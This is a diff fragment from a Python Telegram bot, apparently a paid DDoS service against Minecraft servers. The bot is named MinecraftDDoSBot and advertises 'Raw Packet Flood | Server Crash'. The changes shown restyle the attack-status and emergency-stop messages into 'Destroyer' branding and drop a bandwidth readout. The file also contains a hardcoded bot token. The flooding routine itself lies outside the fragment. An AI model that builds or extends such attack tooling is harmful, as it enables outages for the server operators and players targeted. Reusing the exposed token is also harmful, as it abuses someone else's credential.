+        status_text = "📊 𝕬𝖈𝖙𝖎𝖛𝖊 𝕯𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓𝖘\n\n"
         for attack in user_attacks:
             elapsed = time.time() - attack['start_time']
             packets_per_second = attack['packets_sent'] / elapsed if elapsed > 0 else 0
-            bandwidth_mbps = (attack['bytes_sent'] * 8) / (elapsed * 1000000) if elapsed > 0 else 0
             
             status_text += (
                 f"╔══════════════════════════════╗\n"
@@ -429,10 +452,8 @@ class MinecraftDDoSBot:
                 f"║ 📍 {attack['target']}\n"
                 f"║ ⏱️ {elapsed:.1f}s elapsed\n"
                 f"║ 📦 {attack['packets_sent']:,} packets\n"
-                f"║ ⚡ {bandwidth_mbps:.2f} Mbps\n"
-                f"║ 🔥 {packets_per_second:.0f} pps\n"
-                f"║ 🧵 20 threads\n"
-                f"║ 🟢 STATUS: ATTACKING\n"
+                f"║ ⚡ {packets_per_second:.0f} pps\n"
+                f"║ 🔥 𝕾𝖙𝖆𝖙𝖚𝖘: 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖎𝖓𝖌\n"
                 f"╚══════════════════════════════╝\n\n"
             )
         
@@ -450,16 +471,16 @@ class MinecraftDDoSBot:
         
         if stopped_count > 0:
             await update.message.reply_text(
-                f"🛑 EMERGENCY STOP\n\n"
-                f"✅ Terminated {stopped_count} DDoS attacks\n"
-                f"🔒 All floods stopped\n"
-                f"🟢 System safe"
+                f"🛑 𝕰𝖒𝖊𝖗𝖌𝖊𝖓𝖈𝖞 𝕾𝖙𝖔𝖕\n\n"
+                f"✅ 𝕿𝖊𝖗𝖒𝖎𝖓𝖆𝖙𝖊𝖉 {stopped_count} 𝖉𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓𝖘\n"
+                f"🔒 𝕬𝖑𝖑 𝖆𝖙𝖙𝖆𝖈𝖐𝖘 𝖘𝖙𝖔𝖕𝖕𝖊𝖉\n"
+                f"🟢 𝕾𝖞𝖘𝖙𝖊𝖒 𝖘𝖆𝖋𝖊"
             )
         else:
             await update.message.reply_text(
-                "ℹ️ SYSTEM INFO\n\n"
-                "No active DDoS attacks found\n"
-                "Bot is currently idle"
+                "ℹ️ 𝕾𝖞𝖘𝖙𝖊𝖒 𝕴𝖓𝖋𝖔\n\n"
+                "𝕹𝖔 𝖆𝖈𝖙𝖎𝖛𝖊 𝖉𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓𝖘 𝖋𝖔𝖚𝖓𝖉\n"
+                "𝕭𝖔𝖙 𝖎𝖘 𝖈𝖚𝖗𝖗𝖊𝖓𝖙𝖑𝖞 𝖎𝖉𝖑𝖊"
             )
 
     def run(self):
@@ -475,12 +496,13 @@ class MinecraftDDoSBot:
         application.add_handler(CommandHandler("stop", self.stop))
         
         # Start the bot
-        print("🎮 Minecraft DDoS Bot - Professional Service Activated")
-        print("⚡ UDP Flood | 🎯 Server Crash | 🔥 20 Threads")
+        print("🎮 Minecraft Destroyer Bot - Professional Service Activated")
+        print("💥 Raw Packet Flood | 🎯 Server Crash | 🔥 Multi-Threaded")
         application.run_polling()
 
 # Bot Activation
 if __name__ == "__main__":
+    import os
     BOT_TOKEN = "8458872310:AAFLv38vIePwGrl8ccSGK-eDX2FS2Jcmj4E"
     
     bot = MinecraftDDoSBot(BOT_TOKEN)
